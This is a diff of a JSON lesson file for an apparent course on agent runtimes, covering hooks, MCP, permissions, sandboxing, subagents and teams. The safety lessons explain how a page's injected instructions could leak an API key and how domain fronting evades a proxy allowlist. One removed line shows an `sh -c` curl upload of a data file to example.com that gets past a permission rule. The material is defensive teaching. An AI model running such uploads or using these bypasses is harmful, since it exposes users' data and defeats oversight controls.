@@ -1797,7 +1797,7 @@
       "summary": "Change what a run sends and does without changing the loop.",
       "opens": "idea",
       "minutes": 6,
-      "takeaway": "A **hook** is your code, called by the loop at fixed places: **before a request**, **before a tool call** and **after it**. A line it adds to a request lasts for that request; a result it changes is what the conversation keeps.",
+      "takeaway": "A **hook** is your code, called by the loop at fixed places: **before a request**, **before a tool call** and **after it**. What it adds to a request is sent but **never saved**, so it adds it again each time; a result it changes is **saved as changed**. That fits a line every request should carry, a write to refuse and a key to mask.",
       "concepts": [
         {
           "title": "Several hooks run in order",
@@ -1805,7 +1805,7 @@
         },
         {
           "title": "A run can hand its hooks a value",
-          "text": "The application passes a value with each run, such as who the user is. It is never stored in the session."
+          "text": "The app passes a value with each run, such as who the user is. It is never stored in the Session."
         }
       ],
       "source": "agent/loop.py",
@@ -1859,11 +1859,11 @@
       "short": "Skills",
       "summary": "Keep instructions out of the request until the model asks for them.",
       "minutes": 10,
-      "takeaway": "A **skill** is a folder: a file of instructions, and any files it bundles. Context lists each skill in **one line**, and the full text enters a request only after **the model asks for it**.",
+      "takeaway": "Every request lists each skill in **one line**: its name and what it is for. Its full instructions enter a request only **once the model asks** for them, through read_skill.",
       "concepts": [
         {
           "title": "Tools can load the same way",
-          "text": "Many tools can be held while every request offers the same few: a search returns the definitions of the others, and the model calls them through call_tool. Tool Search, in Tools at Scale, shows how."
+          "text": "Many tools can be held while every request offers the same few: a search returns the definitions of the others, and the model calls them through call_tool. [Tool Search](#/lesson/discovery/0) shows how."
         },
         {
           "title": "A skill is read, not run",
@@ -1932,11 +1932,11 @@
       "concepts": [
         {
           "title": "A call can ask first",
-          "text": "The application chooses which of a server’s tools to offer. A call asks first, as [Approval](#/lesson/safety/0) shows, unless the application trusts the server and the tool says it only reads."
+          "text": "The app chooses which of a server’s tools to offer. Each call is put to the user before it runs, unless the app **trusts the server** and the tool says it only reads: the next lesson, [Approval](#/lesson/safety/0), is that question."
         },
         {
           "title": "Resources and prompts",
-          "text": "A server offers more than tools: **resources** to read, which the model reaches through `read_mcp_resource`, and **prompts** for the person to pick and fill in. Example 11’s server has one of each, and its model reads the style note before it calls a tool."
+          "text": "A server offers more than tools: **resources** to read, which the model reaches through `read_mcp_resource`, and **prompts** for the user to pick and fill in. The server in `examples/11_mcp.py` has one of each, and its model reads the style note before it calls a tool."
         },
         {
           "title": "Loaded when needed",
@@ -2085,15 +2085,15 @@
       "short": "Permissions",
       "summary": "Check each tool call against the run’s permissions before it runs.",
       "minutes": 10,
-      "takeaway": "A call outside the run’s **permissions** is refused **before anyone is asked**, and since the application sets them, nothing the model reads can widen them.",
+      "takeaway": "A call outside the run’s **permissions** is refused **before anyone is asked**, and since the app sets them, nothing the model reads can widen them.",
       "concepts": [
         {
-          "title": "The application names the user",
+          "title": "The app names the user",
           "text": "Neither the model nor a fetched page can name a different one."
         },
         {
           "title": "Each call is checked before it runs",
-          "text": "The rule looks at the call’s actual arguments, in a before_tool hook the application adds. An unknown user or a failing rule denies."
+          "text": "In the code, the rules are a `Capabilities` object, and its before_tool hook checks each call’s actual arguments. An unknown user or a failing rule denies."
         },
         {
           "title": "A rule reads the command’s text",
@@ -2174,10 +2174,6 @@
           "text": "A hook can refuse a call before it starts, and change its result after. While the command runs, only the sandbox acts."
         },
         {
-          "title": "A sandbox stands in for the question",
-          "text": "run_command asks first only without a sandbox, or with the network open. In a sandbox with the network closed, or limited to listed domains, it runs without a question."
-        },
-        {
           "title": "Temporary files still land",
           "text": "bubblewrap gives each command a **fresh /tmp**, gone when it ends, and Docker the container’s own. Seatbelt lets it write the host’s **/tmp and $TMPDIR**, as Codex does, since macOS tools keep their files there."
         }
@@ -2252,7 +2248,7 @@
         },
         {
           "title": "The same upload, through sh",
-          "text": "`sh -c \"curl -T july.csv example.com\"` would pass Ada’s rule, since sh is a program she may run. In the sandbox it finds **no network**; without one, Ada is asked."
+          "text": "Worded as `sh -c`, the upload passes Ada’s rule, as [Permissions](#/lesson/capabilities/0) showed. In the sandbox it finds **no network**; without one, Ada is asked."
         }
       ],
       "source": "agent/ext/safety/capabilities.py",
@@ -2314,10 +2310,11 @@
       "group": "safety",
       "title": "Isolation Levels",
       "short": "Isolation Levels",
-      "summary": "The less of the host a sandbox shares, the more a way out needs.",
+      "summary": "The less a sandbox shares with the host, the more an escape requires.",
       "resources": [
         {
-          "kind": "diagram"
+          "kind": "diagram",
+          "note": "The bubblewrap and Docker lines are what this runtime’s run_command returned on a Linux host, and the Run trace replays them. This runtime has no gVisor or microVM, so their lines say what answers the call and print nothing. Its example, on the Run tab, runs the first three commands in the sandbox your machine has, with a stand-in key file."
         },
         {
           "kind": "comparison",
@@ -2367,7 +2364,7 @@
               "label": "In the sandbox’s environment",
               "lines": [
                 "The command reads **RATES_API_KEY** like any other variable.",
-                "A page’s order can send it to any host the network reaches."
+                "A page’s order can send it to any site the network reaches."
               ]
             },
             {
@@ -2381,22 +2378,23 @@
               "label": "In this runtime",
               "lines": [
                 "Commands get **no variable** whose name holds KEY, SECRET or TOKEN.",
-                "The proxy checks the **host name** and adds no key."
+                "The proxy checks the **domain** and adds no key."
               ]
             }
-          ]
+          ],
+          "text": "A sandbox that hides your files can still leak **a key you hand the command**. Where the key is kept decides it."
         }
       ],
       "minutes": 7,
       "takeaway": "A sandbox is as strong as what it **shares with the host**. A process sandbox and a container share the **kernel**, a microVM only the **hypervisor**, a remote machine **nothing** of yours. A key the command never holds is one it cannot leak.",
       "concepts": [
         {
-          "title": "Allowed hosts still carry data",
-          "text": "An allowlist names **hosts**, not what goes to them: a key a command has read can leave in a request to an allowed one. The proxy checks only the name in CONNECT: inside the tunnel a request can name another site on the same CDN, which is **domain fronting**."
+          "title": "Allowed domains still carry data",
+          "text": "An allowlist names **domains**, not what goes to them, so a key a command has read can leave in a request to an allowed one. Over HTTPS the proxy sees only the domain a connection opens with; inside, a request can name another site of the same provider, a trick called **domain fronting**."
         },
         {
           "title": "A key over HTTPS",
-          "text": "Over HTTPS a proxy sees **CONNECT and a host name**. To add a key it must end TLS with a certificate authority the sandbox trusts, which this one does not."
+          "text": "Over HTTPS a proxy sees **only the domain**, and the request itself is encrypted. To add a key it must decrypt the request, posing as the site with a certificate the sandbox trusts, which this one does not."
         },
         {
           "title": "Hide what stays readable",
@@ -2451,7 +2449,7 @@
         "sandbox",
         "injection"
       ],
-      "project": "Run the July report’s commands where Kim’s AWS keys are out of reach, and keep the rates service’s key on the host.",
+      "project": "Run the July report’s commands where Ada’s AWS keys are out of reach, and keep the rates service’s key on the host.",
       "referenceLabel": "Sandbox and safety"
     },
     {
@@ -2473,7 +2471,7 @@
           "text": "What was found is read from the conversation’s own tool results. A new conversation starts again without it."
         },
         {
-          "title": "The application names the groups",
+          "title": "The app names the groups",
           "text": "It says what each group holds. For MCP tools, each server is a group."
         },
         {
@@ -2550,7 +2548,7 @@
       "concepts": [
         {
           "title": "Decided once",
-          "text": "Which tools ride in every request is set at startup: a tool list that changes mid-conversation **restarts the provider’s cache**."
+          "text": "Which tools ride in every request is set at startup, since a tool list that changes mid-conversation **starts the prompt cache over**."
         },
         {
           "title": "The cached list is for searching",
@@ -2558,7 +2556,7 @@
         },
         {
           "title": "The server says how fresh",
-          "text": "A server on MCP 2026-07-28 gives `ttlMs` with its list, and **0 when it gives none**: such a list is never reused. An older server’s list is kept a day."
+          "text": "A server on MCP 2026-07-28 sends `ttlMs`, how long its list stays valid, and a list sent with **0 or none is never reused**. An older server never sends one, and its list is kept a day."
         }
       ],
       "resources": [
@@ -2568,7 +2566,7 @@
         {
           "kind": "context",
           "title": "What each request’s tool definitions take",
-          "text": "Every request sends its tools’ definitions again. All 104 take 8,602 tokens; word_count and shout, with find_tools and call_tool to search for the rest, take 387.",
+          "text": "Every request sends its tools’ definitions again. All 104 tools of the three servers, 2 + 100 + 2, take 8,602 tokens; word_count and shout, with find_tools and call_tool to search for the rest, take 387.",
           "groups": [
             {
               "label": "Every tool in every request",
@@ -2641,7 +2639,7 @@
             [
               "Eager start, in parallel: this lesson, Claude Code",
               "**Startup time.** It takes as long as the slowest server.",
-              "**Sign-ins one at a time.** Two servers that ask cannot share the terminal."
+              "**Sign-ins one at a time.** Servers that need an OAuth login in the browser ask the user in turn."
             ],
             [
               "Lazy start from a cached list: lazy_start here, Claude Code’s discovery cache, Codex’s lazy stdio startup",
@@ -2723,23 +2721,11 @@
         {
           "kind": "terms",
           "title": "Code Mode",
-          "text": "**Code Mode** is Cloudflare’s name, from September 2025, for a tool program in a full programming language: the model writes code that calls its tools, and the code runs in a **sandbox**. Research had tried the idea first: **CodeAct**, in February 2024, had the model act by writing Python that an interpreter ran. Anthropic described the same idea for MCP servers, and the Claude API offers it as programmatic tool calling.",
+          "text": "**Code Mode** is Cloudflare’s name, from September 2025, for the same idea in a full language: the model writes code that calls its tools, and a **sandbox** runs it. The Claude API offers it as programmatic tool calling, and CodeAct, a 2024 paper, tried it first. Three reports measured what it saves; the chapter has more.",
           "items": [
             [
               "[Wang et al.: actions as Python code](https://arxiv.org/abs/2402.01030), Feb 2024",
               "**Up to 20% higher.** CodeAct’s success rate on its own benchmark, against JSON or text actions."
-            ],
-            [
-              "[Cloudflare: tools as a TypeScript API](https://blog.cloudflare.com/code-mode/), Sep 2025",
-              "**A TypeScript API.** The model gets one tool, which runs code in a V8 isolate."
-            ],
-            [
-              "[Anthropic: MCP servers as files to read](https://www.anthropic.com/research/code-execution-with-mcp), Nov 2025",
-              "**A file per tool.** The agent reads only those it needs: 2,000 tokens in place of 150,000."
-            ],
-            [
-              "[Claude API: programmatic tool calling](https://platform.claude.com/docs/en/agents-and-tools/tool-use/programmatic-tool-calling)",
-              "**Async Python functions.** Each tool whose `allowed_callers` names the code execution tool becomes one, in Anthropic’s container."
             ],
             [
               "[Anthropic: a travel budget checked in code](https://www.anthropic.com/research/advanced-tool-use), Nov 2025",
@@ -2748,10 +2734,6 @@
             [
               "[Cloudflare: an entire API in two tools](https://blog.cloudflare.com/code-mode-mcp/), Feb 2026",
               "**About 1,000 tokens.** That covers over 2,500 endpoints, which took 1.17 million without Code Mode."
-            ],
-            [
-              "[Patel et al.: tools as code in 14 models](https://arxiv.org/abs/2608.06370), Aug 2026",
-              "**11 of 14 models.** Code calling typed Python stubs matched or beat native JSON calls on BFCL v4."
             ]
           ]
         },
@@ -2819,7 +2801,7 @@
       "concepts": [
         {
           "title": "What a program may contain",
-          "text": "Before it runs, the runtime **refuses** a program that uses anything but tool calls, loops, conditions, arithmetic, plain data and the helpers len, sum and range. Each call inside still passes the run’s checks, and one that needs approval is refused unless the program can ask."
+          "text": "Before it runs, the runtime **refuses** a program that uses anything but tool calls, loops, conditions, arithmetic, plain data and the helpers len, sum and range. Each call inside still passes the run’s checks, and one that needs approval is refused, unless the app gave the program a way to ask the user."
         },
         {
           "title": "Call limit",
@@ -2906,6 +2888,10 @@
               ],
               "rows": [
                 [
+                  "Read the page, sheet and style",
+                  "**Nothing.** The three reads can start at once."
+                ],
+                [
                   "Look up contacts",
                   "**The attendee sheet.** The lookup starts from its names."
                 ],
@@ -2929,7 +2915,11 @@
                 ],
                 [
                   "Result: when ready",
-                  "**The finished data.** It joins the next model request, under the same task ID."
+                  "**The finished data.** It is queued until the next model request, which it joins."
+                ],
+                [
+                  "wait_tasks: while nothing is in",
+                  "**A pause.** It returns as soon as any one task is done."
                 ]
               ]
             }
@@ -2948,21 +2938,21 @@
           "rows": [
             [
               "One call per request",
-              "**After its own read.** Other reads run in separate turns."
+              "**After its own read.** Each other read takes a model request of its own."
             ],
             [
-              "Together, one group",
-              "**After the whole group.** This runtime’s loop runs its calls one after another."
+              "Together, in one batch",
+              "**After every read.** The loop runs a batch’s calls one after another; the next request carries them all."
             ],
             [
               "In the background",
-              "**At the next request.** After the sheet finishes; other reads go on."
+              "**At the next request.** Once the sheet is done, while the other reads go on."
             ]
           ]
         }
       ],
       "minutes": 12,
-      "takeaway": "A tool may finish during a request. The model can use its result **when the next request starts**.",
+      "takeaway": "A background tool returns **a task ID at once**, so the model keeps working. Its result joins **the first request that starts after it finishes**.",
       "concepts": [
         {
           "title": "A run may end first",
@@ -3054,7 +3044,7 @@
         {
           "kind": "context",
           "title": "What each request carries",
-          "text": "The same comparison, done by the parent alone or by two children. A child’s request carries **its own task and its own reads**; the parent gets back **only the answers**.",
+          "text": "The same comparison, done by the parent alone or by two children. A child’s request carries **its own task and its own reads**; the parent gets back **only the answers**. One comes as a **notice**: an entry the runtime adds to the conversation in a role of its own, so the model can tell it apart from what you said.",
           "groups": [
             {
               "label": "The parent reads both licenses",
@@ -3223,7 +3213,7 @@
               "notice"
             ]
           ],
-          "note": "Sizes are illustrative; the example prints none. The parent’s request ends as its example records it: requests’ answer from wait_agent, then httpx’s as a notice."
+          "note": "The parent’s request falls from 4,800 tokens to 1,730, but the three requests together take 7,450: children keep the parent’s context small, not the total. The parent waits for the requests reader; the httpx reader’s answer arrives unasked, as a notice. Sizes are illustrative; the example prints none."
         },
         {
           "kind": "terms",
@@ -3239,7 +3229,7 @@
             ],
             [
               "Children kept on disk",
-              "**A SQLite file each.** A ChildJournal keeps each child’s Session apart; none is a branch of the parent’s."
+              "**A SQLite file each.** A ChildJournal saves each child’s Session to a file of its own, which outlives the process."
             ]
           ]
         },
@@ -3263,7 +3253,7 @@
             [
               "While they run",
               "**The lead waits.** For the whole set to finish.",
-              "**Wait or go on.** An uncollected report joins the next request."
+              "**Wait or go on.** The parent can answer you while its children run."
             ],
             [
               "Changing a child’s course",
@@ -3282,11 +3272,11 @@
         },
         {
           "title": "Collecting answers",
-          "text": "The parent can **wait for a specific child**. Other finished answers arrive before the parent’s next request."
+          "text": "The parent can **wait for a specific child**. An answer it has not collected arrives as a notice before its next request."
         },
         {
           "title": "The parent keeps answering",
-          "text": "The parent can **check**, **message** or **list** its children and answer you meanwhile. A report it has not collected joins **its next request**."
+          "text": "The parent can **check**, **message** or **list** its children, and answer you, while they run."
         }
       ],
       "source": "agent/ext/agents/subagents.py",
@@ -3586,7 +3576,7 @@
             [
               "Past max_running",
               "**Refused.** The spawn returns a tool error.",
-              "**Waits its turn.** Items start in order."
+              "**Queued.** Each item starts, in order, as a slot frees."
             ],
             [
               "While children run",
@@ -3614,7 +3604,7 @@
         },
         {
           "title": "Time and cost",
-          "text": "Elapsed time follows **the longest lane**. Cost is **every child’s requests** added up, however many run at once."
+          "text": "Elapsed time follows **the busiest slot**. Cost is **every child’s requests** added up, however many run at once."
         },
         {
           "title": "Another Swarm",
@@ -3819,37 +3809,32 @@
         },
         {
           "kind": "comparison",
-          "title": "Subagent, handoff or team",
+          "title": "Subagent or handoff",
           "columns": [
             "",
             "Subagent",
-            "Handoff",
-            "Team"
+            "Handoff"
           ],
           "rows": [
             [
               "Who answers",
               "**The parent.** It answers from what the child returns.",
-              "**The other agent.** It answers from its next reply on.",
-              "**The lead.** It answers from what teammates report."
+              "**The other agent.** It answers from its next reply on."
             ],
             [
               "What it sees",
               "**Its task.** Only messages the parent sends are added to it.",
-              "**The whole conversation**",
-              "**Its own Session.** It is kept in memory between runs."
+              "**The whole conversation**"
             ],
             [
               "Work comes back",
               "**Yes.** It returns as a result or a notice.",
-              "**No.** Only a transfer back returns the conversation.",
-              "**Yes.** It returns as an idle notice."
+              "**No.** Only a transfer back returns the conversation."
             ],
             [
               "In parallel",
               "**Yes.** Children run at once.",
-              "**No.** One agent is active at a time.",
-              "**Yes.** Teammates run at once."
+              "**No.** One agent is active at a time."
             ]
           ]
         }
@@ -3862,8 +3847,8 @@
           "text": "A reply that asks for two transfers gets **the first one**. The second is refused with the name of the agent that took over."
         },
         {
-          "title": "The cache restarts",
-          "text": "The role’s section sits in the **system prompt**, and its tools change with it. Tool definitions come first in a request, so the first request after a handoff reads **nothing** from the cache."
+          "title": "The prompt cache starts over",
+          "text": "The role’s section sits in the **system prompt**, and its tools change with it. Tool definitions come first in a request, so the first request after a handoff reads **nothing** from the prompt cache."
         }
       ],
       "source": "agent/ext/agents/handoffs.py",
@@ -3919,7 +3904,7 @@
       "group": "multi-agent",
       "title": "Agent Coordination",
       "short": "Agent Coordination",
-      "summary": "The Board tracks who owns each task and each revision of a shared report.",
+      "summary": "Two agents write one report, and the Board refuses a write from an old revision.",
       "resources": [
         {
           "kind": "flow"
@@ -3935,7 +3920,7 @@
           "rows": [
             [
               "Appendix based on the **empty report**",
-              "**Revision 1.** It holds Ada’s introduction; Bo’s write is refused.",
+              "**Revision 1.** It holds Lea’s introduction; Bo’s write is refused.",
               "**Still running.** Bo keeps the task and the draft."
             ],
             [
@@ -3947,15 +3932,15 @@
         }
       ],
       "minutes": 10,
-      "takeaway": "The Board updates the shared report and marks the task complete **in one transaction**, and it **refuses a write made over a newer report**.",
+      "takeaway": "The Board **refuses a write made from an old revision**, so no agent erases another’s work. A write it accepts updates the report and completes the task **in one transaction**.",
       "concepts": [
         {
           "title": "Ownership",
-          "text": "The app **binds each agent’s identity** to its tools. Only the current owner can publish a claimed task."
+          "text": "The app **binds each agent’s name** into its tools. Only the agent that claimed a task can publish it."
         },
         {
           "title": "Messages between agents",
-          "text": "A message stays in the recipient’s mailbox until they **acknowledge it**, even if they read it twice."
+          "text": "Agents also mail each other through the Board. Reading a message does not remove it; only **acknowledging** it does, so a crash between reading and acting loses nothing."
         }
       ],
       "source": "agent/ext/agents/coordination.py",
@@ -4021,10 +4006,46 @@
       "resources": [
         {
           "kind": "diagram"
+        },
+        {
+          "kind": "comparison",
+          "title": "Subagent or teammate",
+          "columns": [
+            "",
+            "Subagent",
+            "Teammate"
+          ],
+          "rows": [
+            [
+              "Who answers you",
+              "**The parent.** It answers from what its children return.",
+              "**The lead.** It answers from what its teammates send back."
+            ],
+            [
+              "When its task ends",
+              "**It is done.** A new task needs a new child.",
+              "**It goes idle.** Its Session waits in memory for the next message."
+            ],
+            [
+              "Where its work comes from",
+              "**The parent.** One task, given when it is spawned.",
+              "**Tasks and messages.** It claims tasks on the Board, and a message starts its next run."
+            ],
+            [
+              "Who can message it",
+              "**Its parent alone.** Through send_agent, before its next request.",
+              "**Any member.** By name, through send_message."
+            ],
+            [
+              "How its answer returns",
+              "**Result or notice.** From wait_agent, or before the parent’s next request.",
+              "**An idle notice.** To the lead, as its run ends."
+            ]
+          ]
         }
       ],
       "minutes": 10,
-      "takeaway": "Teammates **keep their Sessions** in memory between runs. A message waits in the recipient’s mailbox: an idle teammate **starts its next run** with it, and a busy one reads it before its next request. Each run that ends reaches the lead as an **idle notice** with its answer, and wakes the lead the same way.",
+      "takeaway": "A teammate **keeps its Session** between tasks. A message waits in its mailbox: an idle teammate **starts its next run** with it, and a busy one reads it before its next model request. Each run that ends reaches the lead as an **idle notice** with its answer, which wakes the lead.",
       "concepts": [
         {
           "title": "Who sent it",
@@ -4032,11 +4053,11 @@
         },
         {
           "title": "Waking a teammate",
-          "text": "The message is the **input of the next run**: the team stores it in the teammate’s Session as a notice and resumes it. Nothing is cut short: as with LangChain’s enqueue, a message never interrupts a request already in flight."
+          "text": "The team stores the message in the teammate’s Session as a notice and resumes it, so the message is **the input of its next run**. As with LangChain’s enqueue, it never interrupts a model request already under way."
         },
         {
           "title": "Approval still asks",
-          "text": "A message **grants nothing**. A teammate’s call that needs approval still waits for the lead’s thread to ask."
+          "text": "A message **grants nothing**. A teammate’s call that needs approval waits until the user answers, asked from the lead’s run, as a subagent’s call is."
         }
       ],
       "source": "agent/ext/agents/team.py",
@@ -4201,7 +4222,7 @@
         }
       ],
       "minutes": 8,
-      "takeaway": "A remote agent is found by its **card** and given **tasks**. Only the task’s text and the answer cross: its tools, prompt and Session **stay on its side**. As a child of Subagents it is spawned, waited for and cancelled **like a local one**.",
+      "takeaway": "A remote agent is found by its **card** and given **tasks**. Only the task’s text and the answer cross: its tools, prompt and Session **stay on its side**. Spawned as a child, it is waited for and cancelled **like a local one**.",
       "concepts": [
         {
           "title": "One context, one Session",
@@ -4213,11 +4234,7 @@
         },
         {
           "title": "Transport, not coordination",
-          "text": "A2A carries tasks and answers. **Splitting the work**, keeping **shared state** consistent and **settling conflicting answers** stay with the application: here, the parent."
-        },
-        {
-          "title": "Version 1.0 only",
-          "text": "Every request carries `A2A-Version: 1.0`. One without it is taken for 0.3, and **refused** with the version error."
+          "text": "A2A carries tasks and answers. **Splitting the work**, keeping **shared state** consistent and **settling conflicting answers** stay with the caller: here, the parent."
         }
       ],
       "source": "agent/ext/agents/a2a.py",
